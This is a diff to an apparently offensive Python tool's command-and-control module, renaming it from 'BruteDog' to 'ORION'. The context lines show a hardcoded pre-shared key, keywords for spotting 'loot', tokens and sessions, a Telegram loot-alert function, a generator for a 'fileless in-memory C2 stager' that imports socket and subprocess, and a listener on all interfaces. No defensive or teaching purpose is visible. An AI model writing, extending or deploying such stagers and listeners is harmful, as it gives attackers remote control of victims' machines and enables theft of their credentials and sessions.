@@ -29,7 +29,7 @@ BASE_DIR = Path(__file__).resolve().parent.parent
 PAYLOAD_DIR = BASE_DIR / "reports" / "payloads"
 EVIDENCE_DIR = BASE_DIR / "nexus_evidence"
 
-DEFAULT_PSK = b"BruteDogApexEliteAdversarialC22026!"
+DEFAULT_PSK = b"OrionApexEliteAdversarialC22026!"
 
 HIGH_VALUE_KEYWORDS = [
     "critical", "bypass", "success", "loot", "token", "session", 
@@ -51,7 +51,7 @@ def broadcast_tg_alert_sync(loot_type, details):
 
 def generate_apex_stager(listener_ip: str, listener_port: int, psk: bytes = DEFAULT_PSK) -> str:
     psk_b64 = base64.b64encode(psk).decode('utf-8')
-    stager_code = f'''# BruteDog v8.8 Apex Fileless In-Memory C2 Stager
+    stager_code = f'''# ORION v1.0 Apex Fileless In-Memory C2 Stager
 import socket, subprocess, os, sys, platform, time, base64, json, hashlib
 
 PSK = base64.b64decode("{psk_b64}")
@@ -126,7 +126,7 @@ if __name__ == "__main__":
     spawn_apex_c2()
 '''
     PAYLOAD_DIR.mkdir(parents=True, exist_ok=True)
-    payload_path = PAYLOAD_DIR / "brutedog_apex_stager.py"
+    payload_path = PAYLOAD_DIR / "orion_apex_stager.py"
     payload_path.write_text(stager_code, encoding="utf-8")
     return str(payload_path)
 
@@ -149,7 +149,7 @@ def xor_encrypt_decrypt(data: bytes, key: bytes) -> bytes:
 async def start_apex_listener(listener_ip: str, listener_port: int, psk: bytes = DEFAULT_PSK):
     EVIDENCE_DIR.mkdir(parents=True, exist_ok=True)
     server = await asyncio.start_server(lambda r, w: handle_apex_connection(r, w, psk), "0.0.0.0", listener_port)
-    print(f"\n\033[38;5;46m[+++] BRUTEDOG PAYLOADS C2 LISTENER ACTIVE on 0.0.0.0:{listener_port} [+++]\033[0m")
+    print(f"\n\033[38;5;46m[+++] ORION PAYLOADS C2 LISTENER ACTIVE on 0.0.0.0:{listener_port} [+++]\033[0m")
     async with server:
         await server.serve_forever()
 
